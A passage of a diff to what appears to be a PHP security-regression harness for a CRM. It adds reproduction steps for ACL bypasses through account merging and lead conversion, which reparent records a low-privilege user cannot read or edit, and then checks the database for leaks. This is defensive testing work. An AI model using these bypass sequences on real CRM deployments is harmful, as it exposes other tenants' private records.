+        Email::ENTITY_TYPE => ['read' => 'no'],
         CaseObj::ENTITY_TYPE => ['read' => 'all'],
     ], [
         'portalPermission' => 'no',
@@ -9288,6 +9822,7 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
     $lowAcl = $lowApp->getContainer()->getByClass(Acl::class);
     $lowCanReadSecretOpp = $lowAcl->checkEntityRead($secretOpp);
     $lowCanEditAccountTeams = $lowAcl->checkField(Account::ENTITY_TYPE, 'teams', Table::ACTION_EDIT);
+    $lowCanReadSecretEmailNote = $lowAcl->checkEntityRead($secretEmailNote);
 
     /** @var Merger $merger */
     $merger = $lowApp->getInjectableFactory()->create(Merger::class);
@@ -9343,7 +9878,19 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
         $oppMergeForbidden = true;
     }
 
-    // Inspect DB relations across all 3 independent merge targets.
+    // Exploit Pair 4: merge sourceNoteAcc (unreadable EmailReceived Note) into targetNoteAcc.
+    $noteMergeForbidden = false;
+    try {
+        $merger->process(
+            new ActionParams(Account::ENTITY_TYPE, $targetNoteAcc->getId()),
+            [$sourceNoteAcc->getId()],
+            (object) ['name' => 'BUG32 Target Note Account']
+        );
+    } catch (Forbidden) {
+        $noteMergeForbidden = true;
+    }
+
+    // Inspect DB relations across all 4 independent merge targets.
     $stmtPortalLink = $pdo->prepare(
         'SELECT COUNT(*) FROM account_portal_user WHERE account_id = ? AND user_id = ? AND deleted = 0'
     );
@@ -9361,6 +9908,11 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
     $secretOppAccountAfter = (string) ($stmtOppAccount->fetchColumn() ?: '');
     $secretOppReparentedToTarget = $secretOppAccountAfter === $targetOppAcc->getId();
 
+    $stmtNoteParent = $pdo->prepare('SELECT parent_id FROM note WHERE id = ?');
+    $stmtNoteParent->execute([$secretEmailNote->getId()]);
+    $secretNoteParentAfter = (string) ($stmtNoteParent->fetchColumn() ?: '');
+    $secretEmailNoteReparented = $secretNoteParentAfter === $targetNoteAcc->getId();
+
     // Reload portalUserA & clear ACL cache to prove real cross-tenant Portal read escalation.
     $setupApp->getInjectableFactory()->create(AclCacheClearer::class)->clearForUser($portalUserA);
     /** @var ?User $reloadedPortalUserA */
@@ -9371,12 +9923,14 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
     $sanityOk = !$portalCanReadTargetCaseBefore
         && !$lowCanReadSecretOpp
         && !$lowCanEditAccountTeams
+        && !$lowCanReadSecretEmailNote
         && $cleanMergeOk;
 
     $anyAclBypass = $portalLinkedToTarget
         || $portalCanReadTargetCaseAfter
         || $adminTeamLinkedToTarget
-        || $secretOppReparentedToTarget;
+        || $secretOppReparentedToTarget
+        || $secretEmailNoteReparented;
 
     if (!$sanityOk) {
         $status = 'ERROR';
@@ -9389,18 +9943,20 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
     return [
         'bugId' => BUG_32_ID,
         'status' => $status,
-        'expected' => 'Clean Account merge transfers authorized Contact (positive control), while 3 independent '
+        'expected' => 'Clean Account merge transfers authorized Contact (positive control), while 4 independent '
             . 'merges must NOT link Source Portal User to Target Account (cross-tenant read), attach edit=no '
-            . 'AdminTeam, or reparent unreadable Opportunity.',
+            . 'AdminTeam, reparent unreadable Opportunity, or bulk-reparent unreadable EmailReceived Note.',
         'actual' => sprintf(
-            'sanityOk=%s (cleanMerge=%s, portalReadBefore=%s, canReadOpp=%s, canEditTeams=%s); '
+            'sanityOk=%s (cleanMerge=%s, portalReadBefore=%s, canReadOpp=%s, canEditTeams=%s, canReadEmailNote=%s); '
             . 'pair1Portal[forb=%s, linked=%s, crossCaseRead=%s], '
-            . 'pair2Team[forb=%s, linked=%s], pair3Opp[forb=%s, reparented=%s].',
+            . 'pair2Team[forb=%s, linked=%s], pair3Opp[forb=%s, reparented=%s], '
+            . 'pair4Note[forb=%s, emailNoteReparented=%s].',
             $sanityOk ? 'YES' : 'NO',
             $cleanMergeOk ? 'YES' : 'NO',
             $portalCanReadTargetCaseBefore ? 'YES' : 'NO',
             $lowCanReadSecretOpp ? 'YES' : 'NO',
             $lowCanEditAccountTeams ? 'YES' : 'NO',
+            $lowCanReadSecretEmailNote ? 'YES' : 'NO',
             $portalMergeForbidden ? 'YES' : 'NO',
             $portalLinkedToTarget ? 'YES' : 'NO',
             $portalCanReadTargetCaseAfter ? 'YES' : 'NO',
@@ -9408,6 +9964,8 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
             $adminTeamLinkedToTarget ? 'YES' : 'NO',
             $oppMergeForbidden ? 'YES' : 'NO',
             $secretOppReparentedToTarget ? 'YES' : 'NO',
+            $noteMergeForbidden ? 'YES' : 'NO',
+            $secretEmailNoteReparented ? 'YES' : 'NO',
         ),
         'evidence' => [
             'lowUserId' => $lowUser->getId(),
@@ -9415,13 +9973,16 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
             'portalCanReadTargetCaseBefore' => $portalCanReadTargetCaseBefore,
             'lowCanReadSecretOpp' => $lowCanReadSecretOpp,
             'lowCanEditAccountTeams' => $lowCanEditAccountTeams,
+            'lowCanReadSecretEmailNote' => $lowCanReadSecretEmailNote,
             'portalMergeForbidden' => $portalMergeForbidden,
             'teamMergeForbidden' => $teamMergeForbidden,
             'oppMergeForbidden' => $oppMergeForbidden,
+            'noteMergeForbidden' => $noteMergeForbidden,
             'portalLinkedToTarget' => $portalLinkedToTarget,
             'portalCanReadTargetCaseAfter' => $portalCanReadTargetCaseAfter,
             'adminTeamLinkedToTarget' => $adminTeamLinkedToTarget,
             'secretOppReparentedToTarget' => $secretOppReparentedToTarget,
+            'secretEmailNoteReparented' => $secretEmailNoteReparented,
         ],
         'sourceFile' => $sourceFile,
     ];
@@ -10449,7 +11010,7 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
         Lead::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all'],
         Contact::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all'],
         Opportunity::ENTITY_TYPE => ['create' => 'yes', 'read' => 'all', 'edit' => 'all'],
-        Account::ENTITY_TYPE => ['create' => 'no', 'read' => 'all', 'edit' => 'no'],
+        Account::ENTITY_TYPE => ['create' => 'no', 'read' => 'all', 'edit' => 'own'],
         CaseObj::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
         Meeting::ENTITY_TYPE => ['create' => 'yes', 'read' => 'own', 'edit' => 'own'],
         Call::ENTITY_TYPE => ['create' => 'yes', 'read' => 'own', 'edit' => 'own'],
@@ -10559,6 +11120,7 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
     // Vector 5b: edit=no Meeting on $leadB MUST NOT be reparented via the `else if ($account)` branch to $readOnlyAccount.
     $readOnlyAccount = $em->createEntity(Account::ENTITY_TYPE, [
         'name' => 'BUG38 ReadOnly Account',
+        'assignedUserId' => $otherOwner->getId(),
     ]);
     $leadB = $em->createEntity(Lead::ENTITY_TYPE, [
         'firstName' => 'Bug38',
@@ -10583,10 +11145,87 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
         'assignedUserId' => $otherOwner->getId(),
     ]);
 
+    // --- Lead C (converts to Contact referencing EDITABLE Account, NO Opportunity): ---
+    // Exercises ALL `else if ($account)` branches independently of `edit=no` Account rejection on Lead B.
+    $editableAccount = $em->createEntity(Account::ENTITY_TYPE, [
+        'name' => 'BUG38 Editable Account',
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $leadC = $em->createEntity(Lead::ENTITY_TYPE, [
+        'firstName' => 'Bug38',
+        'lastName' => 'LeadC',
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $leadCOwnMeeting = $em->createEntity(Meeting::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC Caller Own Meeting',
+        'status' => Meeting::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 7200),
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadC->getId(),
+        'leadsIds' => [$leadC->getId()],
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $leadCCaseMeeting = $em->createEntity(Meeting::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC Case Meeting (Attendee Only)',
+        'status' => Meeting::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 7200),
+        'parentType' => CaseObj::ENTITY_TYPE,
+        'parentId' => $unrelatedCase->getId(),
+        'leadsIds' => [$leadC->getId()],
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $leadCCaseCall = $em->createEntity(Call::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC Case Call (Attendee Only)',
+        'status' => Call::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 5400),
+        'parentType' => CaseObj::ENTITY_TYPE,
+        'parentId' => $unrelatedCase->getId(),
+        'leadsIds' => [$leadC->getId()],
+        'assignedUserId' => $caller->getId(),
+    ]);
+    $leadCOtherMeeting = $em->createEntity(Meeting::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC OtherOwner Meeting',
+        'status' => Meeting::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 7200),
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadC->getId(),
+        'leadsIds' => [$leadC->getId()],
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+    $leadCOtherCall = $em->createEntity(Call::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC OtherOwner Call',
+        'status' => Call::STATUS_PLANNED,
+        'dateStart' => gmdate('Y-m-d H:i:s', $nowTs + 3600),
+        'dateEnd' => gmdate('Y-m-d H:i:s', $nowTs + 5400),
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadC->getId(),
+        'leadsIds' => [$leadC->getId()],
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+    $leadCAdminEmail = $em->createEntity(Email::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC Forbidden Admin Email',
+        'status' => Email::STATUS_ARCHIVED,
+        'parentType' => Lead::ENTITY_TYPE,
+        'parentId' => $leadC->getId(),
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+    $leadCAdminDoc = $em->createEntity(Document::ENTITY_TYPE, [
+        'name' => 'BUG38 LeadC Forbidden Admin Document',
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+    $em->getRDBRepositoryByClass(Lead::class)
+        ->getRelation($leadC, 'documents')
+        ->relate($leadCAdminDoc);
+
     $callerApp = reproBootAuthenticatedApp($applicationParams, $callerName, $callerPass);
     /** @var Acl $callerAcl */
     $callerAcl = $callerApp->getContainer()->getByClass(Acl::class);
     $aclSanityOk = !$callerAcl->checkEntityEdit($readOnlyAccount)
+        && $callerAcl->checkEntityEdit($editableAccount)
         && $callerAcl->checkEntityEdit($ownLeadMeeting)
         && $callerAcl->checkEntityEdit($ownLeadCall)
         && $callerAcl->checkEntityEdit($callerCaseMeeting)
@@ -10596,7 +11235,14 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
         && !$callerAcl->checkEntityEdit($otherLeadBMeeting)
         && !$callerAcl->checkEntityRead($adminEmail)
         && !$callerAcl->checkEntityRead($adminDoc)
-        && $callerAcl->checkEntityEdit($callerDoc);
+        && $callerAcl->checkEntityEdit($callerDoc)
+        && $callerAcl->checkEntityEdit($leadCOwnMeeting)
+        && $callerAcl->checkEntityEdit($leadCCaseMeeting)
+        && $callerAcl->checkEntityEdit($leadCCaseCall)
+        && !$callerAcl->checkEntityEdit($leadCOtherMeeting)
+        && !$callerAcl->checkEntityEdit($leadCOtherCall)
+        && !$callerAcl->checkEntityRead($leadCAdminEmail)
+        && !$callerAcl->checkEntityRead($leadCAdminDoc);
 
     /** @var LeadConvertService $convertService */
     $convertService = $callerApp->getInjectableFactory()->create(LeadConvertService::class);
@@ -10735,7 +11381,93 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
         || ($leadBMtgRow['parent_type'] ?? '') !== Lead::ENTITY_TYPE
         || ($leadBMtgRow['parent_id'] ?? '') !== $leadB->getId();
 
-    $controlsOk = $aclSanityOk && $ownMeetingReparentedOk && $ownCallReparentedOk;
+    // Run Lead C conversion (Contact referencing EDITABLE Account, NO Opportunity) — Vector 6a..6f.
+    $convertedC = $convertService->convert(
+        $leadC->getId(),
+        LeadConvertValues::create()->with(Contact::ENTITY_TYPE, (object) [
+            'firstName' => 'Bug38',
+            'lastName' => 'ConvertedContactC',
+            'accountId' => $editableAccount->getId(),
+        ]),
+        new LeadConvertParams(true),
+    );
+    $newContactCId = (string) ($convertedC->get('createdContactId') ?? '');
+
+    // Positive control on `else if ($account)` branch: caller own LeadC Meeting MUST reparent to $editableAccount.
+    $stmtLeadCOwnMtg = $pdo->prepare('SELECT parent_type, parent_id FROM meeting WHERE id = ?');
+    $stmtLeadCOwnMtg->execute([$leadCOwnMeeting->getId()]);
+    $leadCOwnMtgRow = $stmtLeadCOwnMtg->fetch(PDO::FETCH_ASSOC);
+    $leadCOwnMtgReparentedOk = is_array($leadCOwnMtgRow)
+        && ($leadCOwnMtgRow['parent_type'] ?? '') === Account::ENTITY_TYPE
+        && ($leadCOwnMtgRow['parent_id'] ?? '') === $editableAccount->getId();
+
+    // Vector 6a/6b: Case-parented Meeting & Call on Lead C MUST stay on Case:$unrelatedCase.
+    $stmtLeadCCaseMtg = $pdo->prepare('SELECT parent_type, parent_id FROM meeting WHERE id = ?');
+    $stmtLeadCCaseMtg->execute([$leadCCaseMeeting->getId()]);
+    $leadCCaseMtgRow = $stmtLeadCCaseMtg->fetch(PDO::FETCH_ASSOC);
+    $v6aCaseMtgHijacked = !is_array($leadCCaseMtgRow)
+        || ($leadCCaseMtgRow['parent_type'] ?? '') !== CaseObj::ENTITY_TYPE
+        || ($leadCCaseMtgRow['parent_id'] ?? '') !== $unrelatedCase->getId();
+
+    $stmtLeadCCaseCall = $pdo->prepare('SELECT parent_type, parent_id FROM `call` WHERE id = ?');
+    $stmtLeadCCaseCall->execute([$leadCCaseCall->getId()]);
+    $leadCCaseCallRow = $stmtLeadCCaseCall->fetch(PDO::FETCH_ASSOC);
+    $v6bCaseCallHijacked = !is_array($leadCCaseCallRow)
+        || ($leadCCaseCallRow['parent_type'] ?? '') !== CaseObj::ENTITY_TYPE
+        || ($leadCCaseCallRow['parent_id'] ?? '') !== $unrelatedCase->getId();
+
+    // Vector 6c/6d: edit=no Meeting & Call on Lead C MUST stay on Lead:$leadC AND not gain new Contact link.
+    $stmtLeadCOtherMtg = $pdo->prepare('SELECT parent_type, parent_id FROM meeting WHERE id = ?');
+    $stmtLeadCOtherMtg->execute([$leadCOtherMeeting->getId()]);
+    $leadCOtherMtgRow = $stmtLeadCOtherMtg->fetch(PDO::FETCH_ASSOC);
+    $leadCOtherMtgRep = !is_array($leadCOtherMtgRow)
+        || ($leadCOtherMtgRow['parent_type'] ?? '') !== Lead::ENTITY_TYPE
+        || ($leadCOtherMtgRow['parent_id'] ?? '') !== $leadC->getId();
+    $leadCOtherMtgContactLinked = false;
+    if ($newContactCId !== '') {
+        $stmtCmC = $pdo->prepare(
+            'SELECT COUNT(*) FROM contact_meeting WHERE meeting_id = ? AND contact_id = ? AND deleted = 0'
+        );
+        $stmtCmC->execute([$leadCOtherMeeting->getId(), $newContactCId]);
+        $leadCOtherMtgContactLinked = (int) $stmtCmC->fetchColumn() > 0;
+    }
+    $v6cEditNoMtgMutated = $leadCOtherMtgRep || $leadCOtherMtgContactLinked;
+
+    $stmtLeadCOtherCall = $pdo->prepare('SELECT parent_type, parent_id FROM `call` WHERE id = ?');
+    $stmtLeadCOtherCall->execute([$leadCOtherCall->getId()]);
+    $leadCOtherCallRow = $stmtLeadCOtherCall->fetch(PDO::FETCH_ASSOC);
+    $leadCOtherCallRep = !is_array($leadCOtherCallRow)
+        || ($leadCOtherCallRow['parent_type'] ?? '') !== Lead::ENTITY_TYPE
+        || ($leadCOtherCallRow['parent_id'] ?? '') !== $leadC->getId();
+    $leadCOtherCallContactLinked = false;
+    if ($newContactCId !== '') {
+        $stmtCcC = $pdo->prepare(
+            'SELECT COUNT(*) FROM call_contact WHERE call_id = ? AND contact_id = ? AND deleted = 0'
+        );
+        $stmtCcC->execute([$leadCOtherCall->getId(), $newContactCId]);
+        $leadCOtherCallContactLinked = (int) $stmtCcC->fetchColumn() > 0;
+    }
+    $v6dEditNoCallMutated = $leadCOtherCallRep || $leadCOtherCallContactLinked;
+
+    // Vector 6e: read/edit=no Email on Lead C MUST stay on Lead:$leadC.
+    $stmtLeadCEmail = $pdo->prepare('SELECT parent_type, parent_id FROM email WHERE id = ?');
+    $stmtLeadCEmail->execute([$leadCAdminEmail->getId()]);
+    $leadCEmailRow = $stmtLeadCEmail->fetch(PDO::FETCH_ASSOC);
+    $v6eEmailReparented = !is_array($leadCEmailRow)
+        || ($leadCEmailRow['parent_type'] ?? '') !== Lead::ENTITY_TYPE
+        || ($leadCEmailRow['parent_id'] ?? '') !== $leadC->getId();
+
+    // Vector 6f: read/edit=no Document on Lead C MUST NOT link to $editableAccount in account_document.
+    $stmtLeadCAccDoc = $pdo->prepare(
+        'SELECT COUNT(*) FROM account_document WHERE account_id = ? AND document_id = ? AND deleted = 0'
+    );
+    $stmtLeadCAccDoc->execute([$editableAccount->getId(), $leadCAdminDoc->getId()]);
+    $v6fAdminDocLinkedToAcc = (int) $stmtLeadCAccDoc->fetchColumn() > 0;
+
+    $controlsOk = $aclSanityOk
+        && $ownMeetingReparentedOk
+        && $ownCallReparentedOk
+        && $leadCOwnMtgReparentedOk;
     $anyBypass = $v1CaseMeetingHijacked
         || $v1bCaseCallHijacked
         || $v2EditNoMeetingMutated
@@ -10743,7 +11475,13 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
         || $v3EmailReparented
         || $v4AdminDocLinkedToOpp
         || $v5DocLinkedToRoAcc
-        || $v5bEditNoMtgToRoAcc;
+        || $v5bEditNoMtgToRoAcc
+        || $v6aCaseMtgHijacked
+        || $v6bCaseCallHijacked
+        || $v6cEditNoMtgMutated
+        || $v6dEditNoCallMutated
+        || $v6eEmailReparented
+        || $v6fAdminDocLinkedToAcc;
 
     if (!$controlsOk) {
         $status = 'ERROR';
@@ -10756,17 +11494,19 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
     return [
         'bugId' => BUG_38_ID,
         'status' => $status,
-        'expected' => 'Converting Lead A reparents caller own Lead-parented Meeting & Call (positive controls), '
-            . 'while leaving caller Case-parented Meeting/Call on their Case, leaving edit=no Meeting/Call and '
-            . 'read/edit=no Email/Document untouched, and on Lead B NOT linking caller Document or reparenting '
-            . 'edit=no Meeting onto edit=no Account.',
+        'expected' => 'Converting Lead A (Opportunity) and Lead C (editable Account) reparents caller own '
+            . 'Lead-parented activities (positive controls), while leaving caller Case-parented Meeting/Call on '
+            . 'their Case, leaving edit=no Meeting/Call and read/edit=no Email/Document untouched on BOTH '
+            . 'Opportunity and Account branches, and on Lead B NOT mutating edit=no Account.',
         'actual' => sprintf(
-            'controls(acl=%s, ownMtg=%s, ownCall=%s); v1Hijack[mtg=%s(%s:%s), call=%s(%s:%s)], '
+            'controls(acl=%s, ownMtg=%s, ownCall=%s, leadCOwnMtg=%s); v1Hijack[mtg=%s(%s:%s), call=%s(%s:%s)], '
             . 'v2EditNo[mtgRep=%s/cm=%s, callRep=%s/cc=%s], v3EmailRep=%s, v4DocOpp=%s, '
-            . 'v5LeadB[docRoAcc=%s, editNoMtgRoAcc=%s, forb=%s].',
+            . 'v5LeadB[docRoAcc=%s, editNoMtgRoAcc=%s, forb=%s], '
+            . 'v6LeadCAccBranch[caseMtg=%s, caseCall=%s, editNoMtg=%s, editNoCall=%s, emailRep=%s, docAcc=%s].',
             $aclSanityOk ? 'YES' : 'NO',
             $ownMeetingReparentedOk ? 'YES' : 'NO',
             $ownCallReparentedOk ? 'YES' : 'NO',
+            $leadCOwnMtgReparentedOk ? 'YES' : 'NO',
             $v1CaseMeetingHijacked ? 'YES' : 'NO',
             $caseMtgTypeAfter,
             $caseMtgIdAfter,
@@ -10782,11 +11522,18 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
             $v5DocLinkedToRoAcc ? 'YES' : 'NO',
             $v5bEditNoMtgToRoAcc ? 'YES' : 'NO',
             $leadBThrewForbidden ? 'YES' : 'NO',
+            $v6aCaseMtgHijacked ? 'YES' : 'NO',
+            $v6bCaseCallHijacked ? 'YES' : 'NO',
+            $v6cEditNoMtgMutated ? 'YES' : 'NO',
+            $v6dEditNoCallMutated ? 'YES' : 'NO',
+            $v6eEmailReparented ? 'YES' : 'NO',
+            $v6fAdminDocLinkedToAcc ? 'YES' : 'NO',
         ),
         'evidence' => [
             'aclSanityOk' => $aclSanityOk,
             'ownMeetingReparentedOk' => $ownMeetingReparentedOk,
             'ownCallReparentedOk' => $ownCallReparentedOk,
+            'leadCOwnMtgReparentedOk' => $leadCOwnMtgReparentedOk,
             'v1CaseMeetingHijacked' => $v1CaseMeetingHijacked,
             'v1bCaseCallHijacked' => $v1bCaseCallHijacked,
             'caseMtgTypeAfter' => $caseMtgTypeAfter,
@@ -10804,6 +11551,12 @@ function runBug38LeadConvertHijacksUnrelatedActivitiesAndEditNoAcl(
             'leadBThrewForbidden' => $leadBThrewForbidden,
             'v5DocLinkedToRoAcc' => $v5DocLinkedToRoAcc,
             'v5bEditNoMtgToRoAcc' => $v5bEditNoMtgToRoAcc,
+            'v6aCaseMtgHijacked' => $v6aCaseMtgHijacked,
+            'v6bCaseCallHijacked' => $v6bCaseCallHijacked,
+            'v6cEditNoMtgMutated' => $v6cEditNoMtgMutated,
+            'v6dEditNoCallMutated' => $v6dEditNoCallMutated,
+            'v6eEmailReparented' => $v6eEmailReparented,
+            'v6fAdminDocLinkedToAcc' => $v6fAdminDocLinkedToAcc,
         ],
         'sourceFile' => $sourceFile,
     ];
